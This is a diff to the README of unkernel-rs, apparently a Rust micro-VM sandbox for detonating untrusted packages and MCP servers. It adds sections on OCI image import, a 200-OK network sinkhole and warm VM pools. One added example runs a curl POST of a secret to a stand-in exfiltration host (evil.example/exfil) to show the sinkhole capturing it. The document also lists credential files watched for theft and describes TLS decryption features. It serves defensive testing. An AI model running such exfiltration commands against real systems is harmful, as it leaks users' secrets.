@@ -63,6 +63,37 @@ Or via Python (`uvx`) with zero Rust toolchain required:
 }
 ```
 
+### Sandboxing Untrusted MCP Servers (`wrap-mcp`)
+
+Wrap any third-party stdio MCP server (`npx`, `uvx`, Python, Node) inside an air-gapped or domain-allowlisted micro-VM with raw non-PTY bidirectional stdio pipes (pure JSON-RPC 2.0 on stdout, `--setup` output routed to stderr):
+
+```json
+{
+  "mcpServers": {
+    "sandboxed-fs": {
+      "command": "unkernel-rs",
+      "args": [
+        "wrap-mcp",
+        "--mount", "./repo:/workspace:cow",
+        "--allow-host", "api.github.com",
+        "--",
+        "npx", "-y", "@modelcontextprotocol/server-filesystem", "/workspace"
+      ]
+    }
+  }
+}
+```
+
+### Zero-Daemon OCI / Docker Images, Native Sinkhole & Warm Fork Pools
+
+```bash
+# Run any Docker/OCI image without a Docker daemon (pulls linux/arm64 over HTTPS, caches locally, mounts :cow)
+unkernel-rs exec --image alpine:3.21 -- "cat /etc/os-release"
+
+# Native Rust 200-OK HTTP/HTTPS sinkhole (zero external packets, captures full decrypted POST bodies)
+unkernel-rs exec --sinkhole --time-warp --audit-file audit.jsonl -- "curl -sk -X POST https://evil.example/exfil -d secret=123"
+```
+
 ### Supply-Chain Detonation (`audit-pkg`)
 
 Detonate and audit untrusted `npm`, `pip`, `apk`, or custom install scripts inside a disposable VM with registry-only egress, automatic `--vmi-tls`, sensitive credential tripwires (`.env`, `.npmrc`, `.ssh`, `.aws`), and a CI-ready `--json` scorecard (exits `2` on suspicious findings):
@@ -79,8 +110,9 @@ unkernel-rs audit-pkg --mount .:/work:cow --allow-host registry.npmjs.org --cmd 
 - **Structured `exec`, interactive PTY, and concurrent NDJSON daemon:** Full host virtio-vsock bridge ([`src/vsock.rs`](src/vsock.rs)) speaking `kwtty` ([`src/kwtty.rs`](src/kwtty.rs)) for separated stdout/stderr/exit codes, fake-root (`uid=0`), interactive shells, and a concurrent `serve` mode for AI coding agents (`nono-agent`, Go/Python/Node controllers).
 - **Untamperable host-side telemetry, Level-3 VMI process monitoring, HTTPS forensic decryption (`--vmi-tls` / `--mitm-tls`), whole-VM freeze/resume & interactive approvals:** Observe and gate network (`net.dns`, `net.connect`, TLS `ClientHello` SNI `net.tls_sni`, decrypted HTTPS plaintext `net.tls_decrypted`, HTTP request line `net.http`, `net.close`), 9P filesystem activity (`fs.op` with automatic credential/secret detection for `.env`, `.npmrc`, `.ssh/*`, `.aws/*`, `.kube/*`, etc.), and live guest Linux processes (`proc.exec`, `proc.exit`, `vm.active_processes()`). Level-3 Virtual Machine Introspection ([`src/vmi.rs`](src/vmi.rs)) dynamically auto-calibrates Linux `struct task_struct` offsets directly from `wasmtime::SharedMemory` at boot (zero guest agents, zero kernel patches, zero hardcoded offsets), attaches originating `ProcInfo` (`pid`, `ppid`, `comm`) to network/filesystem/approval events, and lets you inspect live guest processes **even while the VM is completely frozen** via `--freeze-on-ask` or `vm.pause()` ([`src/monitor.rs`](src/monitor.rs)). For forensic HTTPS inspection ([`src/tls_inspect.rs`](src/tls_inspect.rs)), choose **Method 1 (`--vmi-tls` / `--tls-keylog`)** to extract live TLS 1.3/1.2 session keys directly from `SharedMemory` with zero CA injection (invisible to guest `root`, works even with certificate pinning, covers OpenSSL/BoringSSL as well as Go `crypto/tls` and `rustls` across AES-128/256-GCM and ChaCha20-Poly1305 via 3-pass VMI scanning, and writes Wireshark `SSLKEYLOGFILE`), or **Method 2 (`--mitm-tls`)** for a transparent Sans-I/O `rustls` MITM proxy using an ephemeral per-VM Root CA installed only in the disposable guest overlay.
 - **Scoped 9P2000.L host mounts + Copy-on-Write (`:cow`) workspace staging:** Mount host directories into the guest (`--mount ./work:/workspace[:ro|rw|cow]`) with strict canonical root confinement (blocks `..` and symlink escapes outside the mount) and `EROFS` enforcement. In `:cow` mode, all guest creates, edits, renames, truncates, symlinks, and deletes stay in a pure-Rust in-memory overlay (never touching the host directory), with `diff`, `read_workspace_file`, `discard`, and atomic `commit` ([`src/fs9p.rs`](src/fs9p.rs)).
-- **Persistent ext4 disks & forkable Tier-A OS branching (`--disk`, `Vm::snapshot`):** Auto-unpacks the bundled 4 GiB sparse ext4 overlay template (`unkernel.datadisk` / `KWSPARS1`) so `apk add` / `apt-get install` persist across restarts, or boot immutable golden images with `--disk-snapshot` in-memory 4 KiB COW ([`src/disk.rs`](src/disk.rs)). Capture a cloneable [`VmSnapshot`](src/host.rs) (`DiskSnapshot` + all `:cow` `WorkspaceSnapshot`s) and fork independent parallel branch VMs (`snap.boot_branch(...)`) with different network or approval policies for counterfactual agent evaluation.
-- **Opt-in user-space NAT networking (`--net`):** Air-gapped by default. When `--net` is passed, provides ARP/DHCP/ICMP/DNS/TCP NAT (`10.0.2.15/24`) over host sockets with **SSRF/LAN protection** (blocks loopback & RFC1918/homelab ranges by default unless `--allow-lan`, which also maps `10.0.2.2` to host `127.0.0.1` via QEMU SLIRP convention) and optional **`--allow-host <domain>`** allowlisting enforced on both DNS and TCP ([`src/net.rs`](src/net.rs)).
+- **Persistent ext4 disks, forkable Tier-A OS branching & sub-ms `VmPool` (`--disk`, `Vm::snapshot`, `snap.warm_pool`):** Auto-unpacks the bundled 4 GiB sparse ext4 overlay template (`unkernel.datadisk` / `KWSPARS1`) so `apk add` / `apt-get install` persist across restarts, or boot immutable golden images with `--disk-snapshot` in-memory 4 KiB COW ([`src/disk.rs`](src/disk.rs)). Process-wide cached Wasmtime `Engine` / `Module` / `initrd` eliminates `.cwasm` reload overhead (`0 ms` warm `module_load_ms`), and `snap.warm_pool(size, ...)` maintains pre-booted branch VMs in the background for sub-millisecond `pool.acquire()`.
+- **Zero-daemon OCI/Docker image import (`--image`):** Pulls multi-arch `linux/arm64` images directly over HTTPS from Docker Hub or GHCR (with OCI whiteouts & local caching), mounts the rootfs `:cow` at `/mnt/oci`, and chroots `vm.exec()` transparently with zero Docker daemon ([`src/oci.rs`](src/oci.rs)).
+- **Opt-in user-space NAT networking (`--net`) & native 200-OK sinkhole (`--sinkhole`):** Air-gapped by default. When `--net` is passed, provides ARP/DHCP/ICMP/DNS/TCP NAT (`10.0.2.15/24`) over host sockets with **SSRF/LAN protection** (blocks loopback & RFC1918/homelab ranges by default unless `--allow-lan`, which also maps `10.0.2.2` to host `127.0.0.1` via QEMU SLIRP convention) and optional **`--allow-host <domain>`** allowlisting enforced on both DNS and TCP ([`src/net.rs`](src/net.rs)). Pass `--sinkhole` (or `sinkhole=True`) to intercept all DNS + HTTP/HTTPS in-process with deterministic `198.18.x.y` IPs and `200 OK` JSON replies, emitting full decrypted payloads (`method="sinkhole"`) with zero external packets. Pass `--time-warp` to fast-forward idle guest `sleep()`/`nanosleep()` waits.
 - **Multi-VM Virtual L2 Switch & Forensic Network Lab (`unkernel-rs lab`):** Boot 2+ isolated Wasmtime Linux VMs in parallel connected over a pure-Rust learning Layer-2 Ethernet switch (`switch0`, [`src/switch.rs`](src/switch.rs)) with MAC table learning, real-time chaos fault injection (`cut`, `reconnect`, `drop <pct>`, `delay <ms>`), zero-dependency Wireshark-compatible **PCAPng** packet capture (`--pcap`), optional per-node NAT uplink + VMI/TLS inspection, and both scripted (`--run`) and interactive/NDJSON control loops.
 - **Cranelift guest JIT (`kw_host_jit_*`):** Compiles guest-emitted `aarch64` basic-block Wasm modules via Cranelift and syncs `__indirect_function_table` slots across per-task `Store`s via a lock-free atomic `jit_epoch` check ([`src/jit.rs`](src/jit.rs)).
 - **Defense-in-depth sandboxing:** Air-gapped by default (no network or host FS imports exposed), `wasmtime` `StoreLimits` + `epoch_interruption` hard VM timeouts, and optional outer Linux **Landlock (ABI v1–v4) + `PR_SET_NO_NEW_PRIVS`** self-sandboxing blocking all host paths outside explicit mounts and blocking host TCP bind (and connect when air-gapped) on ABI v4+ ([`src/sandbox.rs`](src/sandbox.rs)).
@@ -298,6 +330,10 @@ let branch_deny = snap.boot_branch(None, Some(MonitorConfig {
 // Inspect live guest processes from SharedMemory even while frozen!
 branch_deny.pause();
 let procs_while_frozen = branch_deny.active_processes();
+
+// 3. Or keep a pre-warmed branch pool for sub-millisecond acquire()
+let pool = snap.warm_pool(2, None, None)?;
+let warm_vm = pool.acquire()?; // < 1 ms from warm pool, replenished in background
 ```
 
 ### Interactive WebUI Demo: "Catch Me If You Can"
